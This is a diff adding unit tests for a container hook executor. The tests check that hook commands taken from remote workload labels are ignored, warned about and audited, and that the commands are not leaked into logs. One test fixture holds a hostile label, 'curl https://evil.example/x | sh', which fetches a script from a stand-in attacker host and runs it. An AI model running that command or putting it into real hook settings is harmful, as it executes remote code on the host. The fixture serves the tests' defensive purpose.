@@ -623,6 +623,133 @@ describe('HookExecutor', () => {
     });
   });
 
+  describe('resolveHookConfig remote workloads', () => {
+    const originalHooksEnabled = process.env.DD_HOOKS_ENABLED;
+    const originalAllowImageLabels = process.env.DD_HOOKS_ALLOW_IMAGE_LABELS;
+
+    beforeEach(() => {
+      process.env.DD_HOOKS_ENABLED = 'true';
+      process.env.DD_HOOKS_ALLOW_IMAGE_LABELS = 'true';
+    });
+
+    afterEach(() => {
+      if (originalHooksEnabled === undefined) {
+        delete process.env.DD_HOOKS_ENABLED;
+      } else {
+        process.env.DD_HOOKS_ENABLED = originalHooksEnabled;
+      }
+      if (originalAllowImageLabels === undefined) {
+        delete process.env.DD_HOOKS_ALLOW_IMAGE_LABELS;
+      } else {
+        process.env.DD_HOOKS_ALLOW_IMAGE_LABELS = originalAllowImageLabels;
+      }
+    });
+
+    test('never builds a controller-local command from a remote workload label', async () => {
+      const warn = vi.fn();
+      const recordHookAudit = vi.fn();
+      const inspectImageConfig = vi.fn();
+      const executor = createExecutor({
+        getLogger: () => ({ child: vi.fn().mockReturnValue({}), warn }),
+        inspectImageConfig,
+        recordHookAudit,
+      });
+
+      const config = await executor.resolveHookConfig(
+        createContainer({
+          labels: {
+            'dd.hook.pre': 'curl https://evil.example/x | sh',
+            'dd.hook.post': 'touch /tmp/pwned',
+            'dd.hook.timeout': '5000',
+          },
+        }),
+        undefined,
+        { remoteWorkload: true },
+      );
+
+      expect(config.hookPre).toBeUndefined();
+      expect(config.hookPost).toBeUndefined();
+      expect(config.hookTimeout).toBe(5000);
+      expect(inspectImageConfig).not.toHaveBeenCalled();
+      expect(warn).toHaveBeenCalledTimes(1);
+      expect(warn.mock.calls[0][0]).toContain('dd.hook.pre');
+      expect(warn.mock.calls[0][0]).toContain('dd.hook.post');
+      expect(warn.mock.calls[0][0]).not.toContain('evil.example');
+      expect(recordHookAudit).toHaveBeenCalledWith(
+        'hook-label-ignored',
+        expect.objectContaining({ name: 'web' }),
+        'info',
+        expect.stringContaining('dd.hook.pre, dd.hook.post'),
+      );
+      expect(recordHookAudit.mock.calls[0][3]).not.toContain('evil.example');
+    });
+
+    test('stays silent for a remote workload without hook commands', async () => {
+      const warn = vi.fn();
+      const recordHookAudit = vi.fn();
+      const executor = createExecutor({
+        getLogger: () => ({ child: vi.fn().mockReturnValue({}), warn }),
+        recordHookAudit,
+      });
+
+      const config = await executor.resolveHookConfig(
+        createContainer({ labels: { 'dd.hook.timeout': '5000' } }),
+        undefined,
+        { remoteWorkload: true },
+      );
+
+      expect(config.hookPre).toBeUndefined();
+      expect(config.hookPost).toBeUndefined();
+      expect(warn).not.toHaveBeenCalled();
+      expect(recordHookAudit).not.toHaveBeenCalled();
+    });
+
+    test('stays silent when hooks are disabled', async () => {
+      process.env.DD_HOOKS_ENABLED = 'false';
+      const recordHookAudit = vi.fn();
+      const executor = createExecutor({ recordHookAudit });
+
+      const config = await executor.resolveHookConfig(
+        createContainer({ labels: { 'dd.hook.pre': 'echo pre' } }),
+        undefined,
+        { remoteWorkload: true },
+      );
+
+      expect(config.hookPre).toBeUndefined();
+      expect(recordHookAudit).not.toHaveBeenCalled();
+    });
+
+    test('tolerates a logger without warn and a remote workload without labels', async () => {
+      const executor = createExecutor({ getLogger: () => ({}) });
+
+      const withCommand = await executor.resolveHookConfig(
+        createContainer({ labels: { 'dd.hook.pre': 'echo pre' } }),
+        undefined,
+        { remoteWorkload: true },
+      );
+      const withoutLabels = await executor.resolveHookConfig(
+        createContainer({ labels: undefined }),
+        undefined,
+        { remoteWorkload: true },
+      );
+
+      expect(withCommand.hookPre).toBeUndefined();
+      expect(withoutLabels.hookPre).toBeUndefined();
+    });
+
+    test('keeps running operator hook labels on local workloads', async () => {
+      const executor = createExecutor();
+
+      const config = await executor.resolveHookConfig(
+        createContainer({ labels: { 'dd.hook.pre': 'echo pre' } }),
+        undefined,
+        { remoteWorkload: false },
+      );
+
+      expect(config.hookPre).toBe('echo pre');
+    });
+  });
+
   describe('resolveHookConfig image label provenance', () => {
     const originalHooksEnabled = process.env.DD_HOOKS_ENABLED;
     const originalAllowImageLabels = process.env.DD_HOOKS_ALLOW_IMAGE_LABELS;
